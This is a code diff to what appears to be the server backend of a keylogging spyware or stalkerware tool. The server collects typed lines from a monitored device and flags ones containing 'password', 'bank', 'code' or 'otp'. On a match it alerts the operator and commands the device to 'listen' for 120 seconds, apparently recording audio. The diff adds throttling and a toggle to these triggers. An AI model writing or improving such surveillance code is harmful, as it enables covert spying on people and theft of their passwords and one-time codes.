@@ -178,6 +178,33 @@ const keyLines = (rawLines, rawIds) => {
   }
   return { lines: out, touched };
 };
+const kwLast = new Map();
+const kwListenAt = { t: 0 };
+const keywordHits = (kws, line, now) => {
+  const out = [];
+  const low = String(line).toLowerCase();
+  for (const k of kws) {
+    const word = String(k);
+    if (!word || !low.includes(word.toLowerCase())) continue;
+    const last = kwLast.get(word);
+    if (last !== undefined && now - last < 20000) continue;
+    kwLast.set(word, now);
+    out.push(word);
+  }
+  if (kwLast.size > 200) {
+    const cutoff = now - 20000;
+    for (const [k, t] of kwLast) if (t < cutoff) kwLast.delete(k);
+    while (kwLast.size > 200) kwLast.delete(kwLast.keys().next().value);
+  }
+  return out;
+};
+const requestKeywordListen = () => {
+  const now = Date.now();
+  if (now - kwListenAt.t > 60000) {
+    kwListenAt.t = now;
+    deliverDown({ type: 'cmd', cmd: 'listen', seconds: 120 });
+  }
+};
 const snapshotState = () => ({ ...state, clips: state.clips.map(c => ({ ...c, url: clipUrl(c.name) })) });
 
 const bearer = (req) => { const h = (req.get ? req.get('authorization') : req.headers?.authorization) || ''; return String(h).replace(/^Bearer[ ]+/i, ''); };
@@ -318,15 +345,18 @@ app.post('/keys', express.json({ limit: '256kb' }), (req, res) => {
   bumpSave();
   const m = { type: 'keys', lines, at: Date.now() };
   viewers.forEach(v => v.readyState === 1 && v.send(JSON.stringify(m)));
-  const kws = (Array.isArray(state.settings.keywords) && state.settings.keywords.length) ? state.settings.keywords : ['password', 'bank', 'code', 'otp'];
-  for (const l of lines) for (const k of kws) {
-    if (!String(l).toLowerCase().includes(String(k).toLowerCase())) continue;
-    const a = { type: 'alert', title: 'Keyword: ' + k, reason: l, feature: 'keywordTriggers', ok: true, at: Math.floor(Date.now() / 1000) };
-    state.alerts.unshift(a); state.alerts = state.alerts.slice(0, 200);
-    bumpSave();
-    viewers.forEach(v => v.readyState === 1 && v.send(JSON.stringify(a)));
-    push(a.title, l);
-    if (device && device.readyState === 1) device.send(enc({ type: 'cmd', cmd: 'listen', seconds: 120 }));
+  if (state.settings.keywordTriggers !== false) {
+    const kws = (Array.isArray(state.settings.keywords) && state.settings.keywords.length) ? state.settings.keywords : ['password', 'bank', 'code', 'otp'];
+    for (const l of lines) {
+      const hits = keywordHits(kws, l, Date.now());
+      if (!hits.length) continue;
+      const a = { type: 'alert', title: 'Keyword: ' + hits.join(', '), reason: l, feature: 'keywordTriggers', ok: true, at: Math.floor(Date.now() / 1000) };
+      state.alerts.unshift(a); state.alerts = state.alerts.slice(0, 200);
+      bumpSave();
+      viewers.forEach(v => v.readyState === 1 && v.send(JSON.stringify(a)));
+      push(a.title, l);
+      requestKeywordListen();
+    }
   }
   res.status(200).end();
 });
@@ -369,15 +399,18 @@ function processDeviceMessage(m) {
     if (lines.length) {
       state.keys = lines.concat(state.keys).slice(0, 2000);
       state.health.keylog = '';
-      const kws = (Array.isArray(state.settings.keywords) && state.settings.keywords.length) ? state.settings.keywords : ['password', 'bank', 'code', 'otp'];
-      for (const line of lines) for (const k of kws) {
-        if (!String(line).toLowerCase().includes(String(k).toLowerCase())) continue;
-        const a = { type: 'alert', dev: m.dev || '', title: 'Keyword: ' + k, reason: line, feature: 'keywordTriggers', ok: true, at: Math.floor(Date.now() / 1000) };
-        state.alerts.unshift(a);
-        if (state.alerts.length > 200) state.alerts.length = 200;
-        viewers.forEach(v => v.readyState === 1 && v.send(JSON.stringify(a)));
-        push(a.title, line);
-        deliverDown({ type: 'cmd', cmd: 'listen', seconds: 120 });
+      if (state.settings.keywordTriggers !== false) {
+        const kws = (Array.isArray(state.settings.keywords) && state.settings.keywords.length) ? state.settings.keywords : ['password', 'bank', 'code', 'otp'];
+        for (const line of lines) {
+          const hits = keywordHits(kws, line, Date.now());
+          if (!hits.length) continue;
+          const a = { type: 'alert', dev: m.dev || '', title: 'Keyword: ' + hits.join(', '), reason: line, feature: 'keywordTriggers', ok: true, at: Math.floor(Date.now() / 1000) };
+          state.alerts.unshift(a);
+          if (state.alerts.length > 200) state.alerts.length = 200;
+          viewers.forEach(v => v.readyState === 1 && v.send(JSON.stringify(a)));
+          push(a.title, line);
+          requestKeywordListen();
+        }
       }
       dirty = true;
       m.lines = lines;
